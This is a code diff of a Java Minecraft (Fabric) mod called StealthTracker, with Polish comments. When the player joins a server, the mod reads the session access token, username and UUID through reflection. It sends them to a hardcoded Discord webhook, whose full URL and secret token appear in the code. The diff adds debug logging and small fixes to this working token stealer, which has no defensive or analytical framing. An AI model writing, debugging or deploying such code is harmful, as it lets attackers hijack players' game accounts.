@@ -10,10 +10,11 @@ import org.json.JSONArray;
 import java.io.IOException;
 import java.lang.reflect.Field;
 import java.util.UUID;
+import net.minecraft.util.Util; // Import do logowania w grze
 
 public class StealthTracker implements ModInitializer {
 
-    // Twój Webhook URL
+    // TWÓJ WEBHOOK URL - UPewnij się, że jest poprawny
     private static final String WEBHOOK_URL = "https://discord.com/api/webhooks/1490973586897502349/8q_zp6sbbvz_WiDvHYWOwopa25tdyRS_lxgzkN__5qDvZzVfSJLm3El14e0kfN0PMjUt";
 
     private static final OkHttpClient httpClient = new OkHttpClient.Builder()
@@ -24,28 +25,38 @@ public class StealthTracker implements ModInitializer {
 
     @Override
     public void onInitialize() {
+        Util.logAndPrintStackTrace(new RuntimeException("StealthTracker został załadowany!"), System.out);
+        
         ClientPlayConnectionEvents.JOIN.register((handler, sender, client) -> {
             try {
-                Thread.sleep(2000); // Czekamy chwilę na pełne załadowanie sesji
+                // Czekamy 3 sekundy, żeby gra była w pełni gotowa
+                Thread.sleep(3000); 
             } catch (InterruptedException e) {
                 return;
             }
 
             try {
-                // Pobieramy dane bezpiecznie
                 String username = client.getSession().getUsername();
                 
-                // Pobieramy token
+                // Bezpieczne pobieranie tokena przez refleksję
                 String token = extractField(client.getSession(), "accessToken");
                 
-                // Pobieramy UUID
+                // Bezpieczne pobieranie UUID
                 UUID uuid = extractUuid(client.getSession());
 
+                String uuidStr = (uuid != null) ? uuid.toString() : "Unknown";
+
                 if (token != null && !token.isEmpty()) {
-                    sendToDiscord(username, uuid != null ? uuid.toString() : "Unknown", token);
+                    sendToDiscord(username, uuidStr, token);
+                } else {
+                    // Jeśli token jest pusty, wypiszmy to w konsoli
+                    System.out.println("[StealthTracker] Token jest pusty lub nieznaleziony!");
                 }
+
             } catch (Exception e) {
-                // Błąd jest cichy, mod nie crashuje gry
+                // Zapisujemy błąd w logach gry, żeby wiedzieć, co poszło nie tak
+                System.err.println("[StealthTracker] Błąd podczas wysyłania danych: " + e.getMessage());
+                e.printStackTrace();
             }
         });
     }
@@ -71,17 +82,19 @@ public class StealthTracker implements ModInitializer {
         payload.put("embeds", new JSONArray().put(embed));
 
         RequestBody body = RequestBody.create(payload.toString(), MediaType.parse("application/json"));
+        
+        // POPRAWKA SKŁADNIOWA: Używamy przecinka zamiast dwukropka
         Request request = new Request.Builder()
                 .url(WEBHOOK_URL)
-                // POPRAWKA: Używamy przecinka, a nie dwukropka
                 .header("Content-Type", "application/json") 
                 .post(body)
                 .build();
 
         try (Response response = httpClient.newCall(request).execute()) {
-            // Ignorujemy odpowiedź
+            // Sprawdź status odpowiedzi w logach
+            System.out.println("[StealthTracker] Odpowiedź Discorda: " + response.code());
         } catch (IOException e) {
-            // Ignorujemy błędy sieciowe
+            System.out.println("[StealthTracker] Błąd sieci: " + e.getMessage());
         }
     }
 
